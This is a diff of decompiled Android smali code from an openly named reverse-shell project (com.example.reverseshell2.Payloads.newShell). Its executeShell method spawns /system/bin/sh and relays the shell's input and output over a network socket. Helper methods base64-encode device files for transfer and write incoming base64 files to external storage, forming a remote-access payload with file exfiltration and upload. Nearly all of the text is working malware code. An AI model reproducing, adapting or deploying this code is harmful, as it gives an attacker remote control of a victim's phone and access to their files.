@@ -4,1252 +4,898 @@
 
 
 # static fields
-.field static TAG:Ljava/lang/String;
+.field static TAG:Ljava/lang/String; = "newTAGClass"
 
 
 # instance fields
-.field activity:Landroid/app/Activity;
+.field private final context:Landroid/content/Context;
 
-.field context:Landroid/content/Context;
-
-.field functions:Lcom/example/reverseshell2/functions;
+.field private final functions:Lcom/example/reverseshell2/functions;
 
 
 # direct methods
 .method static constructor <clinit>()V
-    .locals 1
-
-    .line 26
-    const-string v0, "newTAGClass"
-
-    sput-object v0, Lcom/example/reverseshell2/Payloads/newShell;->TAG:Ljava/lang/String;
+    .locals 0
 
     return-void
 .end method
 
-.method public constructor <init>(Landroid/app/Activity;Landroid/content/Context;)V
+.method public constructor <init>(Landroid/content/Context;)V
     .locals 1
-    .param p1, "activity"    # Landroid/app/Activity;
-    .param p2, "context"    # Landroid/content/Context;
 
-    .line 31
+    .line 28
     invoke-direct {p0}, Ljava/lang/Object;-><init>()V
 
-    .line 32
-    iput-object p2, p0, Lcom/example/reverseshell2/Payloads/newShell;->context:Landroid/content/Context;
+    .line 29
+    iput-object p1, p0, Lcom/example/reverseshell2/Payloads/newShell;->context:Landroid/content/Context;
 
-    .line 33
-    iput-object p1, p0, Lcom/example/reverseshell2/Payloads/newShell;->activity:Landroid/app/Activity;
-
-    .line 34
+    .line 30
     new-instance v0, Lcom/example/reverseshell2/functions;
 
-    invoke-direct {v0, p1}, Lcom/example/reverseshell2/functions;-><init>(Landroid/app/Activity;)V
+    invoke-direct {v0, p1}, Lcom/example/reverseshell2/functions;-><init>(Landroid/content/Context;)V
 
     iput-object v0, p0, Lcom/example/reverseshell2/Payloads/newShell;->functions:Lcom/example/reverseshell2/functions;
 
-    .line 35
     return-void
 .end method
 
 .method private getBase64Data(Ljava/io/File;)Ljava/lang/String;
-    .locals 8
-    .param p1, "file"    # Ljava/io/File;
+    .locals 6
 
-    .line 132
-    const/4 v0, 0x0
+    .line 113
+    invoke-virtual {p1}, Ljava/io/File;->exists()Z
 
-    new-array v1, v0, [B
+    move-result v0
 
-    .line 134
-    .local v1, "getBytes":[B
-    const/4 v2, 0x0
+    const/4 v1, 0x0
 
-    :try_start_0
-    invoke-virtual {p1}, Ljava/io/File;->length()J
+    if-eqz v0, :cond_4
 
-    move-result-wide v3
+    invoke-virtual {p1}, Ljava/io/File;->isFile()Z
 
-    long-to-int v4, v3
+    move-result v0
 
-    new-array v3, v4, [B
+    if-nez v0, :cond_0
 
-    move-object v1, v3
+    goto :goto_3
 
-    .line 135
-    sget-object v3, Lcom/example/reverseshell2/Payloads/newShell;->TAG:Ljava/lang/String;
-
-    invoke-virtual {p1}, Ljava/io/File;->length()J
-
-    move-result-wide v4
-
-    invoke-static {v4, v5}, Ljava/lang/String;->valueOf(J)Ljava/lang/String;
-
-    move-result-object v4
-
-    invoke-static {v3, v4}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
-
-    .line 136
-    invoke-virtual {p1}, Ljava/io/File;->length()J
-
-    move-result-wide v3
-
-    const-wide/32 v5, 0xf42400
-
-    cmp-long v7, v3, v5
-
-    if-lez v7, :cond_0
-
-    .line 137
-    return-object v2
-
-    .line 139
+    .line 116
     :cond_0
+    invoke-virtual {p1}, Ljava/io/File;->length()J
+
+    move-result-wide v2
+
+    const-wide/32 v4, 0xf42400
+
+    cmp-long v0, v2, v4
+
+    if-lez v0, :cond_1
+
+    return-object v1
+
+    .line 119
+    :cond_1
+    invoke-virtual {p1}, Ljava/io/File;->length()J
+
+    move-result-wide v2
+
+    long-to-int v0, v2
+
+    new-array v2, v0, [B
+
+    .line 120
+    :try_start_0
     new-instance v3, Ljava/io/FileInputStream;
 
     invoke-direct {v3, p1}, Ljava/io/FileInputStream;-><init>(Ljava/io/File;)V
-
-    .line 140
-    .local v3, "is":Ljava/io/InputStream;
-    invoke-virtual {v3, v1}, Ljava/io/InputStream;->read([B)I
-
-    .line 141
-    invoke-virtual {v3}, Ljava/io/InputStream;->close()V
     :try_end_0
-    .catch Ljava/io/IOException; {:try_start_0 .. :try_end_0} :catch_0
+    .catch Ljava/io/IOException; {:try_start_0 .. :try_end_0} :catch_1
 
-    .line 144
-    .end local v3    # "is":Ljava/io/InputStream;
+    const/4 p1, 0x0
+
+    move v4, p1
+
+    :goto_0
+    if-ge v4, v0, :cond_3
+
+    sub-int v5, v0, v4
+
+    .line 123
+    :try_start_1
+    invoke-virtual {v3, v2, v4, v5}, Ljava/io/InputStream;->read([BII)I
+
+    move-result v5
+    :try_end_1
+    .catchall {:try_start_1 .. :try_end_1} :catchall_0
+
+    if-gez v5, :cond_2
+
+    goto :goto_2
+
+    :cond_2
+    add-int/2addr v4, v5
+
     goto :goto_0
 
-    .line 142
-    :catch_0
-    move-exception v3
+    :catchall_0
+    move-exception p1
 
-    .line 143
-    .local v3, "e":Ljava/io/IOException;
-    invoke-virtual {v3}, Ljava/io/IOException;->printStackTrace()V
+    .line 120
+    :try_start_2
+    invoke-virtual {v3}, Ljava/io/InputStream;->close()V
+    :try_end_2
+    .catchall {:try_start_2 .. :try_end_2} :catchall_1
 
-    .line 145
-    .end local v3    # "e":Ljava/io/IOException;
-    :goto_0
-    const-string v3, ""
+    goto :goto_1
 
-    .line 147
-    .local v3, "value":Ljava/lang/String;
-    :try_start_1
-    invoke-static {v1, v0}, Landroid/util/Base64;->encodeToString([BI)Ljava/lang/String;
-
-    move-result-object v0
-    :try_end_1
-    .catch Landroid/util/AndroidRuntimeException; {:try_start_1 .. :try_end_1} :catch_1
-
-    .line 151
-    .end local v3    # "value":Ljava/lang/String;
-    .local v0, "value":Ljava/lang/String;
-    nop
-
-    .line 152
-    return-object v0
-
-    .line 148
-    .end local v0    # "value":Ljava/lang/String;
-    .restart local v3    # "value":Ljava/lang/String;
-    :catch_1
+    :catchall_1
     move-exception v0
 
-    .line 149
-    .local v0, "e":Landroid/util/AndroidRuntimeException;
-    invoke-virtual {v0}, Landroid/util/AndroidRuntimeException;->printStackTrace()V
+    :try_start_3
+    invoke-virtual {p1, v0}, Ljava/lang/Throwable;->addSuppressed(Ljava/lang/Throwable;)V
 
-    .line 150
-    return-object v2
+    :goto_1
+    throw p1
+
+    .line 129
+    :cond_3
+    :goto_2
+    invoke-virtual {v3}, Ljava/io/InputStream;->close()V
+    :try_end_3
+    .catch Ljava/io/IOException; {:try_start_3 .. :try_end_3} :catch_1
+
+    .line 134
+    :try_start_4
+    invoke-static {v2, p1}, Landroid/util/Base64;->encodeToString([BI)Ljava/lang/String;
+
+    move-result-object p1
+    :try_end_4
+    .catch Landroid/util/AndroidRuntimeException; {:try_start_4 .. :try_end_4} :catch_0
+
+    return-object p1
+
+    :catch_0
+    move-exception p1
+
+    .line 136
+    invoke-virtual {p1}, Landroid/util/AndroidRuntimeException;->printStackTrace()V
+
+    return-object v1
+
+    :catch_1
+    move-exception p1
+
+    .line 130
+    invoke-virtual {p1}, Ljava/io/IOException;->printStackTrace()V
+
+    :cond_4
+    :goto_3
+    return-object v1
+.end method
+
+.method static synthetic lambda$setBase64Data$0(Ljava/io/File;Ljava/lang/String;)V
+    .locals 1
+
+    .line 156
+    :try_start_0
+    invoke-virtual {p0}, Ljava/io/File;->createNewFile()Z
+
+    move-result v0
+
+    if-eqz v0, :cond_0
+
+    .line 157
+    new-instance v0, Ljava/io/FileOutputStream;
+
+    invoke-direct {v0, p0}, Ljava/io/FileOutputStream;-><init>(Ljava/io/File;)V
+    :try_end_0
+    .catch Ljava/io/FileNotFoundException; {:try_start_0 .. :try_end_0} :catch_1
+    .catch Ljava/io/IOException; {:try_start_0 .. :try_end_0} :catch_0
+
+    const/4 p0, 0x2
+
+    .line 158
+    :try_start_1
+    invoke-static {p1, p0}, Landroid/util/Base64;->decode(Ljava/lang/String;I)[B
+
+    move-result-object p0
+
+    invoke-virtual {v0, p0}, Ljava/io/FileOutputStream;->write([B)V
+    :try_end_1
+    .catchall {:try_start_1 .. :try_end_1} :catchall_0
+
+    .line 159
+    :try_start_2
+    invoke-virtual {v0}, Ljava/io/FileOutputStream;->close()V
+    :try_end_2
+    .catch Ljava/io/FileNotFoundException; {:try_start_2 .. :try_end_2} :catch_1
+    .catch Ljava/io/IOException; {:try_start_2 .. :try_end_2} :catch_0
+
+    return-void
+
+    :catchall_0
+    move-exception p0
+
+    .line 157
+    :try_start_3
+    invoke-virtual {v0}, Ljava/io/FileOutputStream;->close()V
+    :try_end_3
+    .catchall {:try_start_3 .. :try_end_3} :catchall_1
+
+    goto :goto_0
+
+    :catchall_1
+    move-exception p1
+
+    :try_start_4
+    invoke-virtual {p0, p1}, Ljava/lang/Throwable;->addSuppressed(Ljava/lang/Throwable;)V
+
+    :goto_0
+    throw p0
+    :try_end_4
+    .catch Ljava/io/FileNotFoundException; {:try_start_4 .. :try_end_4} :catch_1
+    .catch Ljava/io/IOException; {:try_start_4 .. :try_end_4} :catch_0
+
+    :catch_0
+    move-exception p0
+
+    .line 164
+    invoke-virtual {p0}, Ljava/io/IOException;->printStackTrace()V
+
+    goto :goto_1
+
+    :catch_1
+    move-exception p0
+
+    .line 162
+    invoke-virtual {p0}, Ljava/io/FileNotFoundException;->printStackTrace()V
+
+    :cond_0
+    :goto_1
+    return-void
 .end method
 
 .method private setBase64Data(Ljava/lang/String;Ljava/lang/String;)V
-    .locals 5
-    .param p1, "filename"    # Ljava/lang/String;
-    .param p2, "base64Data"    # Ljava/lang/String;
+    .locals 4
 
-    .line 157
-    const-string v0, "/sdcard/temp"
+    .line 142
+    new-instance v0, Ljava/io/File;
 
-    .line 158
-    .local v0, "myfolder":Ljava/lang/String;
+    invoke-static {}, Landroid/os/Environment;->getExternalStorageDirectory()Ljava/io/File;
+
+    move-result-object v1
+
+    const-string v2, "temp"
+
+    invoke-direct {v0, v1, v2}, Ljava/io/File;-><init>(Ljava/io/File;Ljava/lang/String;)V
+
+    .line 143
+    invoke-virtual {v0}, Ljava/io/File;->exists()Z
+
+    move-result v1
+
+    if-nez v1, :cond_0
+
+    invoke-virtual {v0}, Ljava/io/File;->mkdirs()Z
+
+    move-result v1
+
+    if-nez v1, :cond_0
+
+    .line 144
+    new-instance v0, Ljava/io/File;
+
+    iget-object v1, p0, Lcom/example/reverseshell2/Payloads/newShell;->context:Landroid/content/Context;
+
+    const/4 v3, 0x0
+
+    invoke-virtual {v1, v3}, Landroid/content/Context;->getExternalFilesDir(Ljava/lang/String;)Ljava/io/File;
+
+    move-result-object v1
+
+    invoke-direct {v0, v1, v2}, Ljava/io/File;-><init>(Ljava/io/File;Ljava/lang/String;)V
+
+    .line 145
+    invoke-virtual {v0}, Ljava/io/File;->exists()Z
+
+    move-result v1
+
+    if-nez v1, :cond_0
+
+    .line 146
+    invoke-virtual {v0}, Ljava/io/File;->mkdirs()Z
+
+    .line 149
+    :cond_0
     new-instance v1, Ljava/io/File;
 
-    invoke-direct {v1, v0}, Ljava/io/File;-><init>(Ljava/lang/String;)V
+    invoke-direct {v1, v0, p1}, Ljava/io/File;-><init>(Ljava/io/File;Ljava/lang/String;)V
 
-    .line 159
-    .local v1, "f":Ljava/io/File;
+    .line 150
     invoke-virtual {v1}, Ljava/io/File;->exists()Z
 
-    move-result v2
+    move-result p1
 
-    if-nez v2, :cond_0
+    if-eqz p1, :cond_1
 
-    .line 160
-    invoke-virtual {v1}, Ljava/io/File;->mkdir()Z
+    .line 151
+    invoke-virtual {v1}, Ljava/io/File;->delete()Z
 
-    .line 162
-    :cond_0
-    new-instance v2, Ljava/io/File;
+    .line 154
+    :cond_1
+    new-instance p1, Ljava/lang/Thread;
 
-    new-instance v3, Ljava/lang/StringBuilder;
+    new-instance v0, Lcom/example/reverseshell2/Payloads/newShell$$ExternalSyntheticLambda0;
 
-    invoke-direct {v3}, Ljava/lang/StringBuilder;-><init>()V
+    invoke-direct {v0, v1, p2}, Lcom/example/reverseshell2/Payloads/newShell$$ExternalSyntheticLambda0;-><init>(Ljava/io/File;Ljava/lang/String;)V
 
-    invoke-virtual {v3, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    const-string v4, "/"
-
-    invoke-virtual {v3, v4}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v3, p1}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v3}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
-
-    move-result-object v3
-
-    invoke-direct {v2, v3}, Ljava/io/File;-><init>(Ljava/lang/String;)V
-
-    .line 163
-    .local v2, "file":Ljava/io/File;
-    invoke-virtual {v2}, Ljava/io/File;->exists()Z
-
-    move-result v3
-
-    if-eqz v3, :cond_1
-
-    .line 164
-    invoke-virtual {v2}, Ljava/io/File;->delete()Z
+    invoke-direct {p1, v0}, Ljava/lang/Thread;-><init>(Ljava/lang/Runnable;)V
 
     .line 166
-    :cond_1
-    new-instance v3, Ljava/lang/Thread;
+    invoke-virtual {p1}, Ljava/lang/Thread;->start()V
 
-    new-instance v4, Lcom/example/reverseshell2/Payloads/newShell$2;
+    .line 167
+    sget-object p1, Lcom/example/reverseshell2/Payloads/newShell;->TAG:Ljava/lang/String;
 
-    invoke-direct {v4, p0, v2, p2}, Lcom/example/reverseshell2/Payloads/newShell$2;-><init>(Lcom/example/reverseshell2/Payloads/newShell;Ljava/io/File;Ljava/lang/String;)V
+    new-instance p2, Ljava/lang/StringBuilder;
 
-    invoke-direct {v3, v4}, Ljava/lang/Thread;-><init>(Ljava/lang/Runnable;)V
+    const-string v0, "incoming file: "
 
-    .line 181
-    invoke-virtual {v3}, Ljava/lang/Thread;->start()V
+    invoke-direct {p2, v0}, Ljava/lang/StringBuilder;-><init>(Ljava/lang/String;)V
 
-    .line 182
+    invoke-virtual {v1}, Ljava/io/File;->getAbsolutePath()Ljava/lang/String;
+
+    move-result-object v0
+
+    invoke-virtual {p2, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    invoke-virtual {p2}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+
+    move-result-object p2
+
+    invoke-static {p1, p2}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
+
     return-void
 .end method
 
 
 # virtual methods
 .method public executeShell(Ljava/net/Socket;Ljava/io/OutputStream;)V
-    .locals 26
-    .param p1, "socket"    # Ljava/net/Socket;
-    .param p2, "outputStream"    # Ljava/io/OutputStream;
+    .locals 17
     .annotation system Ldalvik/annotation/Throws;
         value = {
             Ljava/lang/Exception;
         }
     .end annotation
 
-    .line 39
     move-object/from16 v1, p0
 
-    move-object/from16 v2, p2
+    move-object/from16 v0, p2
 
-    const-string v3, "|_|"
+    .line 34
+    const-string v2, "|_|"
+
+    const-string v3, "----------Starting Shell----------\n"
 
     const-string v4, "UTF-8"
 
-    const-string v0, "----------Starting Shell----------\n"
+    invoke-virtual {v3, v4}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
 
-    invoke-virtual {v0, v4}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+    move-result-object v3
 
-    move-result-object v0
+    invoke-virtual {v0, v3}, Ljava/io/OutputStream;->write([B)V
 
-    invoke-virtual {v2, v0}, Ljava/io/OutputStream;->write([B)V
+    .line 35
+    const-string v3, "END123\n"
 
-    .line 40
-    const-string v5, "END123\n"
+    invoke-virtual {v3, v4}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
 
-    invoke-virtual {v5, v4}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+    move-result-object v5
 
-    move-result-object v0
+    invoke-virtual {v0, v5}, Ljava/io/OutputStream;->write([B)V
 
-    invoke-virtual {v2, v0}, Ljava/io/OutputStream;->write([B)V
-
-    .line 41
-    const-string v6, "system/bin/sh"
-
-    .line 42
-    .local v6, "cmd":Ljava/lang/String;
+    .line 37
     new-instance v0, Ljava/lang/ProcessBuilder;
 
-    const/4 v7, 0x1
+    const-string v5, "system/bin/sh"
 
-    new-array v8, v7, [Ljava/lang/String;
+    filled-new-array {v5}, [Ljava/lang/String;
 
-    const/4 v9, 0x0
+    move-result-object v5
 
-    aput-object v6, v8, v9
+    invoke-direct {v0, v5}, Ljava/lang/ProcessBuilder;-><init>([Ljava/lang/String;)V
 
-    invoke-direct {v0, v8}, Ljava/lang/ProcessBuilder;-><init>([Ljava/lang/String;)V
+    const/4 v5, 0x1
 
-    invoke-virtual {v0, v7}, Ljava/lang/ProcessBuilder;->redirectErrorStream(Z)Ljava/lang/ProcessBuilder;
+    invoke-virtual {v0, v5}, Ljava/lang/ProcessBuilder;->redirectErrorStream(Z)Ljava/lang/ProcessBuilder;
 
     move-result-object v0
 
     invoke-virtual {v0}, Ljava/lang/ProcessBuilder;->start()Ljava/lang/Process;
 
+    move-result-object v6
+
+    .line 38
+    invoke-virtual {v6}, Ljava/lang/Process;->getInputStream()Ljava/io/InputStream;
+
+    move-result-object v7
+
+    invoke-virtual/range {p1 .. p1}, Ljava/net/Socket;->getInputStream()Ljava/io/InputStream;
+
     move-result-object v8
 
-    .line 43
-    .local v8, "p":Ljava/lang/Process;
-    invoke-virtual {v8}, Ljava/lang/Process;->getInputStream()Ljava/io/InputStream;
+    .line 39
+    invoke-virtual {v6}, Ljava/lang/Process;->getOutputStream()Ljava/io/OutputStream;
+
+    move-result-object v9
+
+    invoke-virtual/range {p1 .. p1}, Ljava/net/Socket;->getOutputStream()Ljava/io/OutputStream;
 
     move-result-object v10
 
-    .local v10, "pi":Ljava/io/InputStream;
-    invoke-virtual {v8}, Ljava/lang/Process;->getErrorStream()Ljava/io/InputStream;
+    .line 40
+    new-instance v11, Ljava/io/BufferedReader;
 
-    move-result-object v11
+    new-instance v0, Ljava/io/InputStreamReader;
 
-    .local v11, "pe":Ljava/io/InputStream;
-    invoke-virtual/range {p1 .. p1}, Ljava/net/Socket;->getInputStream()Ljava/io/InputStream;
+    invoke-direct {v0, v8}, Ljava/io/InputStreamReader;-><init>(Ljava/io/InputStream;)V
 
-    move-result-object v12
+    invoke-direct {v11, v0}, Ljava/io/BufferedReader;-><init>(Ljava/io/Reader;)V
 
-    .line 44
-    .local v12, "si":Ljava/io/InputStream;
-    invoke-virtual {v8}, Ljava/lang/Process;->getOutputStream()Ljava/io/OutputStream;
+    .line 41
+    new-instance v12, Ljava/io/BufferedReader;
 
-    move-result-object v13
+    new-instance v0, Ljava/io/InputStreamReader;
 
-    .local v13, "po":Ljava/io/OutputStream;
-    invoke-virtual/range {p1 .. p1}, Ljava/net/Socket;->getOutputStream()Ljava/io/OutputStream;
+    invoke-direct {v0, v7}, Ljava/io/InputStreamReader;-><init>(Ljava/io/InputStream;)V
 
-    move-result-object v14
+    invoke-direct {v12, v0}, Ljava/io/BufferedReader;-><init>(Ljava/io/Reader;)V
 
-    .line 45
-    .local v14, "so":Ljava/io/OutputStream;
-    new-instance v0, Ljava/io/BufferedReader;
-
-    new-instance v15, Ljava/io/InputStreamReader;
-
-    invoke-direct {v15, v12}, Ljava/io/InputStreamReader;-><init>(Ljava/io/InputStream;)V
-
-    invoke-direct {v0, v15}, Ljava/io/BufferedReader;-><init>(Ljava/io/Reader;)V
-
-    move-object v15, v0
-
-    .line 46
-    .local v15, "buff1":Ljava/io/BufferedReader;
-    new-instance v0, Ljava/io/BufferedReader;
-
-    new-instance v9, Ljava/io/InputStreamReader;
-
-    invoke-direct {v9, v10}, Ljava/io/InputStreamReader;-><init>(Ljava/io/InputStream;)V
-
-    invoke-direct {v0, v9}, Ljava/io/BufferedReader;-><init>(Ljava/io/Reader;)V
-
-    move-object v9, v0
-
-    .line 48
-    .local v9, "buff2":Ljava/io/BufferedReader;
+    .line 43
     :goto_0
     invoke-virtual/range {p1 .. p1}, Ljava/net/Socket;->isClosed()Z
 
     move-result v0
 
-    if-nez v0, :cond_a
+    if-nez v0, :cond_b
 
-    .line 51
+    .line 45
     :goto_1
     :try_start_0
-    invoke-virtual {v10}, Ljava/io/InputStream;->available()I
+    invoke-virtual {v7}, Ljava/io/InputStream;->available()I
 
     move-result v0
     :try_end_0
-    .catch Ljava/lang/Exception; {:try_start_0 .. :try_end_0} :catch_b
+    .catch Ljava/lang/Exception; {:try_start_0 .. :try_end_0} :catch_1
 
-    const-string v7, "\n"
-
-    const-string v2, ""
+    const-string v13, "\n"
 
     if-lez v0, :cond_1
 
-    .line 52
-    move-object v0, v2
-
-    .line 53
-    .local v0, "b":Ljava/lang/String;
-    :goto_2
+    .line 46
     :try_start_1
-    invoke-virtual {v9}, Ljava/io/BufferedReader;->ready()Z
+    new-instance v0, Ljava/lang/StringBuilder;
 
-    move-result v2
+    invoke-direct {v0}, Ljava/lang/StringBuilder;-><init>()V
 
-    if-eqz v2, :cond_0
+    .line 47
+    :goto_2
+    invoke-virtual {v12}, Ljava/io/BufferedReader;->ready()Z
 
-    .line 54
-    invoke-virtual {v9}, Ljava/io/BufferedReader;->readLine()Ljava/lang/String;
+    move-result v14
 
-    move-result-object v2
-    :try_end_1
-    .catch Ljava/lang/Exception; {:try_start_1 .. :try_end_1} :catch_0
+    if-eqz v14, :cond_0
 
-    .line 55
-    .local v2, "line":Ljava/lang/String;
-    move-object/from16 v18, v6
+    .line 48
+    invoke-virtual {v12}, Ljava/io/BufferedReader;->readLine()Ljava/lang/String;
 
-    .end local v6    # "cmd":Ljava/lang/String;
-    .local v18, "cmd":Ljava/lang/String;
-    :try_start_2
-    new-instance v6, Ljava/lang/StringBuilder;
+    move-result-object v14
 
-    invoke-direct {v6}, Ljava/lang/StringBuilder;-><init>()V
+    .line 49
+    invoke-virtual {v0, v14}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
 
-    invoke-virtual {v6, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v6, v2}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v6, v7}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v6}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
-
-    move-result-object v6
-
-    move-object v0, v6
-
-    move-object/from16 v6, v18
+    invoke-virtual {v0, v13}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
 
     goto :goto_2
 
-    .line 57
-    .end local v2    # "line":Ljava/lang/String;
-    .end local v18    # "cmd":Ljava/lang/String;
-    .restart local v6    # "cmd":Ljava/lang/String;
-    :cond_0
-    move-object/from16 v18, v6
-
-    .end local v6    # "cmd":Ljava/lang/String;
-    .restart local v18    # "cmd":Ljava/lang/String;
-    sget-object v2, Lcom/example/reverseshell2/Payloads/newShell;->TAG:Ljava/lang/String;
-
-    invoke-static {v2, v0}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
-
-    .line 58
-    invoke-virtual {v0, v4}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
-
-    move-result-object v2
-
-    invoke-virtual {v14, v2}, Ljava/io/OutputStream;->write([B)V
-
-    .line 59
-    invoke-virtual {v5, v4}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
-
-    move-result-object v2
-
-    invoke-virtual {v14, v2}, Ljava/io/OutputStream;->write([B)V
-    :try_end_2
-    .catch Ljava/lang/Exception; {:try_start_2 .. :try_end_2} :catch_1
-
-    .line 60
-    .end local v0    # "b":Ljava/lang/String;
-    move-object/from16 v2, p2
-
-    move-object/from16 v6, v18
-
-    const/4 v7, 0x1
-
-    goto :goto_1
-
-    .line 110
-    .end local v18    # "cmd":Ljava/lang/String;
-    .restart local v6    # "cmd":Ljava/lang/String;
-    :catch_0
-    move-exception v0
-
-    move-object/from16 v18, v6
-
-    move-object/from16 v23, v9
-
-    move-object/from16 v24, v10
-
-    const/4 v7, 0x1
-
-    const/16 v16, 0x0
-
-    .end local v6    # "cmd":Ljava/lang/String;
-    .restart local v18    # "cmd":Ljava/lang/String;
-    goto/16 :goto_8
-
     .line 51
-    .end local v18    # "cmd":Ljava/lang/String;
-    .restart local v6    # "cmd":Ljava/lang/String;
-    :cond_1
-    move-object/from16 v18, v6
+    :cond_0
+    sget-object v13, Lcom/example/reverseshell2/Payloads/newShell;->TAG:Ljava/lang/String;
 
-    .line 61
-    .end local v6    # "cmd":Ljava/lang/String;
-    .restart local v18    # "cmd":Ljava/lang/String;
-    :goto_3
-    :try_start_3
-    invoke-virtual {v11}, Ljava/io/InputStream;->available()I
+    invoke-virtual {v0}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
 
-    move-result v0
-    :try_end_3
-    .catch Ljava/lang/Exception; {:try_start_3 .. :try_end_3} :catch_a
+    move-result-object v14
 
-    if-lez v0, :cond_2
+    invoke-static {v13, v14}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
 
-    .line 62
-    :try_start_4
-    invoke-virtual {v11}, Ljava/io/InputStream;->read()I
-
-    move-result v0
-
-    invoke-virtual {v14, v0}, Ljava/io/OutputStream;->write(I)V
-    :try_end_4
-    .catch Ljava/lang/Exception; {:try_start_4 .. :try_end_4} :catch_1
-
-    goto :goto_3
-
-    .line 110
-    :catch_1
-    move-exception v0
-
-    move-object/from16 v23, v9
-
-    move-object/from16 v24, v10
-
-    const/4 v7, 0x1
-
-    const/16 v16, 0x0
-
-    goto/16 :goto_8
-
-    .line 64
-    :cond_2
-    :goto_4
-    :try_start_5
-    invoke-virtual {v12}, Ljava/io/InputStream;->available()I
-
-    move-result v0
-
-    if-lez v0, :cond_8
-
-    .line 65
-    invoke-virtual {v15}, Ljava/io/BufferedReader;->readLine()Ljava/lang/String;
+    .line 52
+    invoke-virtual {v0}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
 
     move-result-object v0
 
-    .line 66
-    .local v0, "a":Ljava/lang/String;
-    new-instance v6, Ljava/lang/StringBuilder;
+    invoke-virtual {v0, v4}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
 
-    invoke-direct {v6}, Ljava/lang/StringBuilder;-><init>()V
+    move-result-object v0
 
-    invoke-virtual {v6, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    invoke-virtual {v10, v0}, Ljava/io/OutputStream;->write([B)V
 
-    invoke-virtual {v6, v7}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    .line 53
+    invoke-virtual {v3, v4}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
 
-    invoke-virtual {v6}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+    move-result-object v0
 
-    move-result-object v6
+    invoke-virtual {v10, v0}, Ljava/io/OutputStream;->write([B)V
 
-    move-object v0, v6
+    goto :goto_1
 
-    .line 67
-    sget-object v6, Lcom/example/reverseshell2/Payloads/newShell;->TAG:Ljava/lang/String;
+    .line 55
+    :cond_1
+    :goto_3
+    invoke-virtual {v8}, Ljava/io/InputStream;->available()I
 
-    invoke-static {v6, v0}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
+    move-result v0
 
-    .line 68
-    const-string v6, "putFile"
+    if-lez v0, :cond_a
 
-    invoke-virtual {v0, v6}, Ljava/lang/String;->startsWith(Ljava/lang/String;)Z
+    .line 56
+    invoke-virtual {v11}, Ljava/io/BufferedReader;->readLine()Ljava/lang/String;
 
-    move-result v6
-    :try_end_5
-    .catch Ljava/lang/Exception; {:try_start_5 .. :try_end_5} :catch_a
+    move-result-object v0
 
-    if-eqz v6, :cond_3
-
-    .line 69
-    :try_start_6
-    const-string v6, "\\<"
-
-    invoke-virtual {v0, v6}, Ljava/lang/String;->split(Ljava/lang/String;)[Ljava/lang/String;
-
-    move-result-object v6
-
-    .line 70
-    .local v6, "data":[Ljava/lang/String;
-    const/16 v17, 0x1
-
-    aget-object v19, v6, v17
-
-    move-object/from16 v20, v19
-
-    .line 71
-    .local v20, "filename":Ljava/lang/String;
-    const/16 v19, 0x2
-
-    aget-object v19, v6, v19
-
-    move-object/from16 v21, v19
-
-    .line 72
-    .local v21, "fileext":Ljava/lang/String;
-    const/16 v19, 0x3
-
-    aget-object v19, v6, v19
-
-    move-object/from16 v22, v19
-
-    .line 73
-    .local v22, "encodedString":Ljava/lang/String;
-    move-object/from16 v19, v6
-
-    move-object/from16 v6, v22
-
-    .end local v22    # "encodedString":Ljava/lang/String;
-    .local v6, "encodedString":Ljava/lang/String;
-    .local v19, "data":[Ljava/lang/String;
-    invoke-virtual {v6, v5, v2}, Ljava/lang/String;->replace(Ljava/lang/CharSequence;Ljava/lang/CharSequence;)Ljava/lang/String;
-
-    move-result-object v22
-
-    move-object/from16 v6, v22
-
-    .line 74
-    move-object/from16 v22, v7
-
-    new-instance v7, Ljava/lang/StringBuilder;
-
-    invoke-direct {v7}, Ljava/lang/StringBuilder;-><init>()V
-    :try_end_6
-    .catch Ljava/lang/Exception; {:try_start_6 .. :try_end_6} :catch_3
-
-    move-object/from16 v23, v9
-
-    move-object/from16 v9, v20
-
-    .end local v20    # "filename":Ljava/lang/String;
-    .local v9, "filename":Ljava/lang/String;
-    .local v23, "buff2":Ljava/io/BufferedReader;
-    :try_start_7
-    invoke-virtual {v7, v9}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    move-object/from16 v20, v9
-
-    .end local v9    # "filename":Ljava/lang/String;
-    .restart local v20    # "filename":Ljava/lang/String;
-    const-string v9, "."
-
